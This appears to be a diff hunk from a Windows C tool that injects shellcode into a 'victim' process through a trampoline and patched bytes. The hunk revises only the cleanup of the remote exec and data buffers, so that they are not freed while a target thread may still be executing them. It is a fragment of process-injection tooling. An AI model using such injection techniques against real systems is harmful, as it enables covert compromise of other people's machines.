@@ -1386,28 +1386,25 @@ cleanup:
                 }
             }
         }
-        if (safe_to_free) {
-            if (exec_buf && VirtualFreeEx(h_proc, exec_buf, 0, MEM_RELEASE)) {
-                printf("[*] cleanup: freed staged exec buffer 0x%p\n", exec_buf);
-            } else if (exec_buf) {
-                fprintf(stderr, "[-] cleanup: VirtualFreeEx(exec 0x%p) failed (error %lu)\n",
-                        exec_buf, GetLastError());
+        /* The completion marker is written before the trampoline restores the
+         * stolen bytes and jumps back. Even after the marker it may still be
+         * preempted inside the trampoline, so do not free the staged buffers
+         * underneath a live target. */
+        if (exec_buf || data_buf) {
+            if (spawned && !keep_victim) {
+                printf("[*] cleanup: staged buffers exec=0x%p data=0x%p will be reclaimed "
+                       "when the spawned victim is terminated\n", exec_buf, data_buf);
+            } else if (!patch_applied) {
+                if (exec_buf) VirtualFreeEx(h_proc, exec_buf, 0, MEM_RELEASE);
+                if (data_buf) VirtualFreeEx(h_proc, data_buf, 0, MEM_RELEASE);
+                printf("[*] cleanup: staged buffers freed (patch was never applied)\n");
+                exec_buf = NULL;
+                data_buf = NULL;
+            } else {
+                printf("[*] cleanup: leaving staged buffers exec=0x%p data=0x%p allocated "
+                       "because a target thread may still be inside the trampoline/shellcode\n",
+                       exec_buf, data_buf);
             }
-            if (data_buf && VirtualFreeEx(h_proc, data_buf, 0, MEM_RELEASE)) {
-                printf("[*] cleanup: freed staged data buffer 0x%p\n", data_buf);
-            } else if (data_buf) {
-                fprintf(stderr, "[-] cleanup: VirtualFreeEx(data 0x%p) failed (error %lu)\n",
-                        data_buf, GetLastError());
-            }
-            exec_buf = NULL;
-            data_buf = NULL;
-        } else if (spawned && !keep_victim) {
-            printf("[*] cleanup: staged buffers exec=0x%p data=0x%p will be reclaimed "
-                   "when the spawned victim is terminated\n", exec_buf, data_buf);
-        } else {
-            printf("[*] cleanup: leaving staged buffers exec=0x%p data=0x%p allocated "
-                   "because a target thread may still be inside the trampoline/shellcode\n",
-                   exec_buf, data_buf);
         }
     }
     if (h_proc) {
